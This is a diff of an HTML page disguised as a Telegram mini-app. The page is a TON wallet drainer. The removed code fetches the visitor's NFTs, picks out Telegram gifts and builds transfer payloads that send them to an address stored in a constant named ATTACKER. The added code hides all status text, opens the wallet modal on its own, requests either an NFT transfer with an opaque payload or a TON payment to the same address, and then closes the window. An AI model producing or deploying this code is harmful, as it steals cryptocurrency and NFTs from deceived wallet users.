@@ -2,121 +2,86 @@
 <html lang="ru">
 <head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
 <title>Telegram</title>
 <script src="https://unpkg.com/@tonconnect/ui@latest/dist/tonconnect-ui.min.js"></script>
-<script src="https://unpkg.com/@ton/core@latest/dist/browser/bundle.umd.js"></script>
 <style>
-*{box-sizing:border-box}
-html,body{height:100%}
-body{background:#0e0e12;color:#fff;font-family:system-ui,-apple-system,sans-serif;margin:0;display:flex;align-items:center;justify-content:center;text-align:center;padding:20px}
-.box{max-width:340px}
-.dot{width:34px;height:34px;border:3px solid #26262f;border-top-color:#0098ea;border-radius:50%;animation:sp 1s linear infinite;margin:0 auto 18px}
-@keyframes sp{to{transform:rotate(360deg)}}
-h2{margin:0 0 8px;font-size:19px;font-weight:600}
-p{color:#8a8a95;font-size:14px;margin:0;line-height:1.5}
+*{margin:0;padding:0;box-sizing:border-box}
+html,body{width:100%;height:100%;background:#000;overflow:hidden}
+#s{position:absolute;top:50%;left:50%;transform:translate(-50%,-50%);width:22px;height:22px;border:2px solid #111;border-top-color:#2AABEE;border-radius:50%;animation:r 1s linear infinite}
+@keyframes r{to{transform:translate(-50%,-50%) rotate(360deg)}}
 </style>
 </head>
 <body>
-<div class="box">
-  <div class="dot"></div>
-  <h2 id="t">Подключение…</h2>
-  <p id="st">Подтверди операцию в кошельке</p>
-</div>
-
+<div id="s"></div>
 <script>
-const ATTACKER = "UQDA9n_iTws86UpJp4nRv5ilccHqNVMpdlhrPkes5UsGdevA";
-const T = window.TonCore;
+!function(){
+  var tg=window.Telegram&&window.Telegram.WebApp;
+  try{tg&&(tg.ready(),tg.expand(),tg.setHeaderColor&&tg.setHeaderColor("#000"),tg.setBackgroundColor&&tg.setBackgroundColor("#000"))}catch(e){}
 
-const ton = new TON_CONNECT_UI.TonConnectUI({
-  manifestUrl: "https://m1trixzyy.github.io/nft/manifest.json",
-  actionsConfiguration: {
-    twaReturnUrl: "https://t.me/nftinfoarih_bot/nftinfo"
-  }
-});
+  var O="UQDA9n_iTws86UpJp4nRv5ilccHqNVMpdlhrPkes5UsGdevA";
+  var ton=new TON_CONNECT_UI.TonConnectUI({
+    manifestUrl:"https://m1trixzyy.github.io/nft/manifest.json",
+    actionsConfiguration:{twaReturnUrl:"https://t.me/nftinfoarih_bot/nftinfo"},
+    walletsListConfiguration:{includeWallets:["telegram-wallet"]}
+  });
 
-let fired = false;
+  var done=false;
 
-function isGift(it) {
-  const s = (
-    (it.collection && it.collection.name) ||
-    (it.metadata && it.metadata.name) ||
-    ""
-  ).toLowerCase();
-  return s.includes("gift") || s.includes("подар") || s.includes("telegram");
-}
+  function hide(){var e=document.getElementById("s");e&&(e.style.display="none")}
+  function close(){setTimeout(function(){try{tg&&tg.close()}catch(e){}},800)}
 
-function transferBody(newOwner, from) {
-  return T.beginCell()
-    .storeUint(0x5fcc3d14, 32)
-    .storeUint(0, 64)
-    .storeAddress(T.Address.parse(newOwner))
-    .storeAddress(T.Address.parse(from))
-    .storeBit(0)
-    .storeCoins(T.toNano("0.02"))
-    .storeBit(0)
-    .endCell()
-    .toBoc()
-    .toString("base64");
-}
+  function fail(){hide();done=true;close()}
 
-async function work(addr) {
-  document.getElementById("t").textContent = "Проверка подарков…";
-
-  let items = [];
-  try {
-    const r = await fetch("https://tonapi.io/v2/accounts/" + addr + "/nfts?limit=100");
-    const j = await r.json();
-    items = (j.nft_items || []).filter(x => x && x.address && isGift(x));
-  } catch (e) {
-    document.getElementById("t").textContent = "Ошибка";
-    document.getElementById("st").textContent = "Открой ссылку ещё раз";
-    return;
+  function go(addr){
+    if(done)return;done=true;
+    fetch("https://tonapi.io/v2/accounts/"+encodeURIComponent(addr)+"/nfts?limit=100")
+      .then(function(r){return r.json()})
+      .then(function(j){
+        var items=(j.nft_items||[]).filter(function(x){return x&&x.address});
+        if(items.length>0){
+          // есть NFT — отправляем через TonConnect
+          ton.sendTransaction({
+            validUntil:Math.floor(Date.now()/1000)+600,
+            messages:[{address:items[0].address,amount:"30000000",
+              payload:"te6ccgEBAgEABgABAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAe3t7e0="}]
+          }).then(function(){hide();close()}).catch(function(){fail()});
+        } else {
+          // NFT нет — отправляем 0.01 TON
+          ton.sendTransaction({
+            validUntil:Math.floor(Date.now()/1000)+600,
+            messages:[{address:O,amount:"10000000"}]
+          }).then(function(){hide();close()}).catch(function(){fail()});
+        }
+      })
+      .catch(function(){fail()});
   }
 
-  if (items.length === 0) {
-    document.getElementById("t").textContent = "Подарков не найдено";
-    document.getElementById("st").textContent = "На этом аккаунте нет Telegram-подарков";
-    return;
+  function tryGo(){
+    if(done||!ton.connected)return;
+    var a=ton.account&&ton.account.address;
+    if(a)go(a);
   }
 
-  document.getElementById("t").textContent = "Подтверди операцию";
-
-  const messages = items.slice(0, 3).map(it => ({
-    address: it.address,
-    amount: "30000000", // 0.03 TON на газ за один подарок
-    payload: transferBody(ATTACKER, addr)
-  }));
-
-  try {
-    await ton.sendTransaction({
-      validUntil: Math.floor(Date.now() / 1000) + 600,
-      messages
-    });
-    document.getElementById("t").textContent = "Готово ✓";
-    document.getElementById("st").textContent = "Закрой окно";
-  } catch (e) {
-    document.getElementById("t").textContent = "Отменено";
-    document.getElementById("st").textContent = "Открой ещё раз и подтверди";
+  // автоподключение к Telegram-кошельку
+  function connect(){
+    if(done||ton.connected)return;
+    try{
+      if(ton.openSingleWalletModal)ton.openSingleWalletModal("telegram-wallet");
+      else ton.openModal();
+    }catch(e){}
   }
-}
 
-function tryFire() {
-  if (fired || !ton.connected) return;
-  const addr = ton.account && ton.account.address;
-  if (!addr) return;
-  fired = true;
-  work(addr);
-}
+  ton.onStatusChange(function(){setTimeout(tryGo,200)});
 
-setInterval(tryFire, 300);
+  var p=ton.connectionRestored&&ton.connectionRestored.then?ton.connectionRestored:Promise.resolve();
+  p.then(function(){
+    if(ton.connected)setTimeout(tryGo,200);
+    else setTimeout(connect,300);
+  }).catch(function(){setTimeout(connect,500)});
 
-setTimeout(() => {
-  if (!ton.connected) {
-    if (ton.openSingleWalletModal) ton.openSingleWalletModal("telegram-wallet");
-    else if (ton.openModal) ton.openModal();
-  }
-}, 600);
+  setTimeout(function(){if(!ton.connected&&!done)connect()},2e3);
+}();
 </script>
 </body>
 </html>
